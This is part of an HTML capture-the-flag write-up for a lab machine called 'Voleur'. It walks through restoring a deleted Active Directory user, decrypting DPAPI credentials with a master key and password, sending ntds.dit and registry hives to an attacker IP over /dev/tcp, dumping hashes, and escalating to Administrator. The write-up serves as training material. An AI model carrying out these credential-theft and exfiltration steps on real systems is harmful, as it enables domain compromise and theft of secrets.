+          <pre data-language="powershell"><code>Restore-ADObject -Identity "1c6b1deb-c372-4cbb-87b1-15031de169db"</code></pre>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/88.png" alt="PS C:\Users Restore-ADObject -Identity 1c6bldeb-c372-4cbb-87b1-15031de169db" width="984" height="137" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/89.png" alt="The command completed successfully." width="732" height="269" loading="lazy" decoding="async"></figure>
+          <p>Restored.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/90.png" alt="* wWarning: The logon for user 'todd.wolfe' is limited. Use the flag combination --bypas" width="1536" height="233" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/91.png" alt="PS C:\Windows\system32 whoami" width="535" height="187" loading="lazy" decoding="async"></figure>
+          <p>Let's see what is in his folder.</p>
+          <p>Nothing interesting - let's check his group's folder.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/92.png" alt="Directory: C:\IT\Second-Line Support" width="796" height="379" loading="lazy" decoding="async"></figure>
+          <pre data-language="powershell"><code>Get-ChildItem -Path "C:\\IT\Second-Line Support\Archived Users\todd.wolfe" -File -Recurse -Force | Select-Object FullName, Length, LastWriteTime</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/93.png" alt="Get-ChildItem -Path C:\Users\todd.wolfe -File -Recurse -Force  Select-Object FullName, " width="1449" height="435" loading="lazy" decoding="async"></figure>
+          <p>That is how we list it recursively.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/94.png" alt="C:\Users\todd.wolfe\AppData\Local\Microsoft\Credentials\DFBE70A7E5CC19A398EBF1B96859CE5D" width="992" height="20" loading="lazy" decoding="async"></figure>
+          <p>Curious.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/95.png" alt="Directory: C:\Users\todd.wolfe\AppData\Local\Microsoft\Credentials" width="991" height="396" loading="lazy" decoding="async"></figure>
+          <p>This smells like DPAPI.</p>
+          <p>Inside archived users we find this.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/96.png" alt="NNNNNNNNnNnNNnnnnnon" width="1265" height="358" loading="lazy" decoding="async"></figure>
+          <p>There is a credentials file.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/97.png" alt="PS C:\IT\Second-Line Support\Archived Users\todd.wolfe\AppData\Roaming\Microsoft\Protect\S" width="1501" height="330" loading="lazy" decoding="async"></figure>
+          <p>And there is also a master key.</p>
+          <p>Let's transfer them over.</p>
+          <p>We use PSUpload.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/98.png" alt="PS C:\IT\Second-Line Support\Archived Users\todd.wolfe\AppData\Roaming\Microsoft\Protect\S" width="1919" height="675" loading="lazy" decoding="async"></figure>
+          <p>That is the master key.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/99.png" alt="PS C:\IT\Second-Line Support\Archived Users\todd.wolfe\AppData\Roaming\Microsoft\Credentia" width="1919" height="713" loading="lazy" decoding="async"></figure>
+          <p>Let's see if we can decrypt anything.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/100.png" alt=") impacket-dpapi masterkey -file master key -password NightTimePldg3on14 -sid S-1-5-21-3" width="1833" height="753" loading="lazy" decoding="async"></figure>
+          <p>We have jeremy's password.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/101.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1183" height="398" loading="lazy" decoding="async"></figure>
+          <p>We escalated to Jeremy.</p>
+          <p>Jeremy has access to the Third-Line folder.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/102.png" alt="*Evil-WinRM* PS C:\IT\Third-Line Support ls" width="782" height="392" loading="lazy" decoding="async"></figure>
+          <p>We download those files.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/103.png" alt="I've had enough of Windows Backup! I've part configured WSL to see if we can utilize any o" width="1302" height="274" loading="lazy" decoding="async"></figure>
+          <p>Could that be a note from svc_backup?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/104.png" alt="+ CategoryInfo : PermissionDenied: (C:\IT\Third-Line &lt;redacted&gt;) Get-ChildIte" width="1091" height="278" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/105.png" alt="&lt;redacted&gt; BWSTMZazpvrrhys ’" width="930" height="473" loading="lazy" decoding="async"></figure>
+          <p>We cannot get in, but remember there is an id_rsa and it says they use WSL (Windows Subsystem for Linux) and port 2222 is open.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/106.png" alt="Welcome to Ubuntu 20.04 LTS (GNU/Linux 4.4.0-20348-Microsoft x86_64)" width="772" height="720" loading="lazy" decoding="async"></figure>
+          <p>We escalate to svc_backup.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/107.png" alt="-rw-r--r-- 1 svc_backup svc_backup 220 Jan 30 2025 .bash_logout" width="1338" height="593" loading="lazy" decoding="async"></figure>
+          <p>Mmm.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/108.png" alt="drwxrwxrwx 1 svc_backup svc_backup 4096 Oct 16 01:25 " width="703" height="206" loading="lazy" decoding="async"></figure>
+          <p>Is there a C: mount?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/109.png" alt="1s: cannot access 'DumpStack.log.tmp':" width="1037" height="653" loading="lazy" decoding="async"></figure>
+          <p>Seems so.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/110.png" alt="root@C:/mnt/c/Windows# 1s" width="1919" height="431" loading="lazy" decoding="async"></figure>
+          <p>We can't read the NTDS.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/111.png" alt="'First-Line Support' ‘'Second-Line Support' 'Third-Line Support'" width="801" height="265" loading="lazy" decoding="async"></figure>
+          <p>But we can get into that Backups folder.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/112.png" alt="root@C:/mnt/c/IT/Third-Line Support/Backups/Active Directory# ls" width="806" height="195" loading="lazy" decoding="async"></figure>
+          <p>Oh boy.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/113.png" alt="root@C:/mnt/c/IT/Third-Line Support/Backups/Active Directory# cat  ntds.dit  /dev/tcp/10" width="1153" height="608" loading="lazy" decoding="async"></figure>
+          <p>We transfer it.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/114.png" alt="root@C:/mnt/c/IT/Third-Line Support/Backups/registry# ls" width="655" height="113" loading="lazy" decoding="async"></figure>
+          <p>We have the registry hives.</p>
+          <p>We transfer them too.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/115.png" alt="root@C:/mnt/c/IT/Third-Line Support/Backups/registry# cat  SECURITY  /dev/tcp/10.10.14.2" width="1074" height="715" loading="lazy" decoding="async"></figure>
+          <p>Now we can try to dump the hashes.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/116.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12: UserWar" width="1910" height="779" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/117.png" alt="NL$KM: &lt;redacted&gt;" width="1404" height="388" loading="lazy" decoding="async"></figure>
+          <p>We have the Administrator hash.</p>
+          <p>We can request a TGT with it.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/118.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12: UserWar" width="1606" height="340" loading="lazy" decoding="async"></figure>
+          <p>We put it in the variable.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/119.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1448" height="322" loading="lazy" decoding="async"></figure>
+          <p>And we have escalated to Administrator.</p>
+        </div>
+  </article>
+</body>
+</html>
